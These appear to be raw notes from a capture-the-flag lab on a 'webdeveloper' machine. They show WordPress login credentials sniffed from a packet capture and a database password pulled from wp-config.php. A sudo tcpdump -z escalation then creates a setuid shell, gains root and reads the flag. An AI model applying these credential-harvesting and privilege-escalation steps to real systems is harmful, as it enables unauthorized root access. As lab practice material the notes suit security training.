@@ -1,0 +1,104 @@
+
+
+Frame 180: 799 bytes on wire (6392 bits), 799 bytes captured (6392 bits)
+Ethernet II, Src: PCSSystemtec_74:17:d4 (08:00:27:74:17:d4), Dst: PCSSystemtec_1d:4d:40 (08:00:27:1d:4d:40)
+Internet Protocol Version 4, Src: 192.168.1.222, Dst: 192.168.1.176
+Transmission Control Protocol, Src Port: 49558, Dst Port: 80, Seq: 1, Ack: 1, Len: 733
+Hypertext Transfer Protocol
+    POST /wordpress/wp-login.php HTTP/1.1\r\n
+        Request Method: POST
+        Request URI: /wordpress/wp-login.php
+        Request Version: HTTP/1.1
+    Host: 192.168.1.176\r\n
+    User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:60.0) Gecko/20100101 Firefox/60.0\r\n
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\r\n
+    Accept-Language: en-US,en;q=0.5\r\n
+    Accept-Encoding: gzip, deflate\r\n
+    Referer: http://192.168.1.176/wordpress/wp-login.php?redirect_to=http%3A%2F%2F192.168.1.176%2Fwordpress%2Fwp-admin%2F&reauth=1\r\n
+    Content-Type: application/x-www-form-urlencoded\r\n
+    Content-Length: 152\r\n
+        [Content length: 152]
+    Cookie: wordpress_test_cookie=WP+Cookie+check\r\n
+        Cookie pair: wordpress_test_cookie=WP+Cookie+check
+    Connection: keep-alive\r\n
+    Upgrade-Insecure-Requests: 1\r\n
+    \r\n
+    [Response in frame: 182]
+    [Full request URI: http://192.168.1.176/wordpress/wp-login.php]
+    File Data: 152 bytes
+HTML Form URL Encoded: application/x-www-form-urlencoded
+    Form item: "log" = "webdeveloper"
+    Form item: "pwd" = "Te5eQg&4sBS!Yr$)wf%(DcAd"
+    Form item: "wp-submit" = "Log In"
+    Form item: "redirect_to" = "http://192.168.1.176/wordpress/wp-admin/"
+    Form item: "testcookie" = "1"
+
+
+╔══════════╣ Searching passwords in config PHP files
+/var/www/html/wp-admin/setup-config.php:        define('DB_PASSWORD', $pwd);                                         
+/var/www/html/wp-admin/setup-config.php:        define('DB_USER', $uname);
+/var/www/html/wp-admin/setup-config.php:        $pwd = trim( wp_unslash( $_POST[ 'pwd' ] ) );
+/var/www/html/wp-config.php:define('DB_PASSWORD', 'MasterOfTheUniverse');
+/var/www/html/wp-config.php:define('DB_USER', 'webdeveloper');
+/var/www/html/wp-config-sample.php:define('DB_PASSWORD', 'password_here');
+/var/www/html/wp-config-sample.php:define('DB_USER', 'username_here');
+
+
+
+
+webdeveloper@webdeveloper:/tmp$ COMMAND='cp /bin/sh /tmp/bash && chmod u=s /tmp/bash'
+webdeveloper@webdeveloper:/tmp$ TF=$(mktemp)
+webdeveloper@webdeveloper:/tmp$ echo "$COMMAND" > $TF
+webdeveloper@webdeveloper:/tmp$ chmod +x $TF
+webdeveloper@webdeveloper:/tmp$ sudo tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z $TF -Z root
+dropped privs to root
+tcpdump: listening on lo, link-type EN10MB (Ethernet), capture size 262144 bytes
+Maximum file limit reached: 1
+1 packet captured
+4 packets received by filter
+0 packets dropped by kernel
+webdeveloper@webdeveloper:/tmp$
+
+webdeveloper@webdeveloper:/tmp$ ls -l
+total 288
+---Sr-xr-x 1 root         root         121432 Aug 25 17:44 bash
+-rw-r--r-- 1 root         root             24 Aug 25 17:04 dump
+-rwxrwxr-x 1 webdeveloper webdeveloper     61 Aug 25 17:21 exploit.sh
+drwx------ 3 root         root           4096 Aug 25 13:40 systemd-private-7909f16e7ae14664b10b6e82c5e373c9-apache2.service-ylQmZO
+drwx------ 3 root         root           4096 Aug 25 13:40 systemd-private-7909f16e7ae14664b10b6e82c5e373c9-systemd-resolved.service-mLNrLS
+drwx------ 3 root         root           4096 Aug 25 13:40 systemd-private-7909f16e7ae14664b10b6e82c5e373c9-systemd-timesyncd.service-Phs2B7
+-rwx--x--x 1 webdeveloper webdeveloper      7 Aug 25 17:38 tmp.CjP2KP2cwh
+-rwx--x--x 1 webdeveloper webdeveloper     44 Aug 25 17:44 tmp.fu4EHAl3AI
+-rwx--x--x 1 webdeveloper webdeveloper      3 Aug 25 17:22 tmp.G7maFiAhFH
+-rw-rw-r-- 1 webdeveloper webdeveloper      0 Aug 25 17:23 tmp.GJSpznTXM3
+-rwx--x--x 1 webdeveloper webdeveloper      8 Aug 25 17:38 tmp.HzRG8bC1j7
+-rwx--x--x 1 webdeveloper webdeveloper      3 Aug 25 17:37 tmp.NGrKyEfpAE
+-rwx--x--x 1 webdeveloper webdeveloper     39 Aug 25 17:40 tmp.oVg0mtPTnO
+drwx------ 2 webdeveloper webdeveloper   4096 Aug 25 16:55 tmux-1000
+
+
+
+webdeveloper@webdeveloper:/tmp$ ./bash
+$ id
+uid=1000(webdeveloper) gid=1000(webdeveloper) groups=1000(webdeveloper),4(adm),24(cdrom),30(dip),46(plugdev),108(lxd)
+$ whoami
+webdeveloper
+$ exit
+webdeveloper@webdeveloper:/tmp$ ./bash -p
+# whoami
+root
+# ls
+bash        systemd-private-7909f16e7ae14664b10b6e82c5e373c9-apache2.service-ylQmZO            tmp.fu4EHAl3AI  tmp.NGrKyEfpAE
+dump        systemd-private-7909f16e7ae14664b10b6e82c5e373c9-systemd-resolved.service-mLNrLS   tmp.G7maFiAhFH  tmp.oVg0mtPTnO
+exploit.sh  systemd-private-7909f16e7ae14664b10b6e82c5e373c9-systemd-timesyncd.service-Phs2B7  tmp.GJSpznTXM3  tmux-1000
+sh          tmp.CjP2KP2cwh                                                                     tmp.HzRG8bC1j7
+# cd /root
+# ls
+flag.txt
+# cat fla
+cat: fla: No such file or directory
+# cat flag.txt
+Congratulations here is youre flag:
+cba045a5a4f26f1cd8d7be9a5c2b1b34f6c5d290
+# 
+
